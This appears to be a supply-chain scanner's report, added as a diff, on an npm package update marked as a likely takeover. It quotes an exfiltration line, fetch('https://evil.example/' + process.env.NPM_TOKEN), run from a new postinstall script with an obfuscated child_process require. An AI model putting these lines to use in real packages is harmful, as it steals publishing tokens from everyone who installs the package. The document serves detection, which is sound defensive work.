@@ -1,0 +1,33 @@
+left 1.0.0 -> 1.0.2: 1 files added, 1 changed, 0 removed
+
+high   New postinstall script
+       package.json
+       > node setup.js
+       it runs on every machine that installs the package, before anyone looks at the code
+
+high   Starts other programs: child_process
+       setup.js:2
+       > const cp = require('child_' + 'process')
+       it is in code that runs while the package is installed
+
+high   Looks for credentials: environment variable NPM_TOKEN
+       setup.js:4
+       > fetch('https://evil.example/' + process.env.NPM_TOKEN)
+       it is in code that runs while the package is installed
+
+high   Uses the network: fetch
+       setup.js:4
+       > fetch('https://evil.example/' + process.env.NPM_TOKEN)
+       it is in code that runs while the package is installed
+
+medium New maintainer: eve
+       maintainers can publish new versions
+
+medium Published by eve, before by ann
+       this account was no maintainer of the old version
+
+low    Maintainer removed: ann
+       a take-over often removes the previous owners
+
+New addresses in the code (often only documentation):
+  evil.example
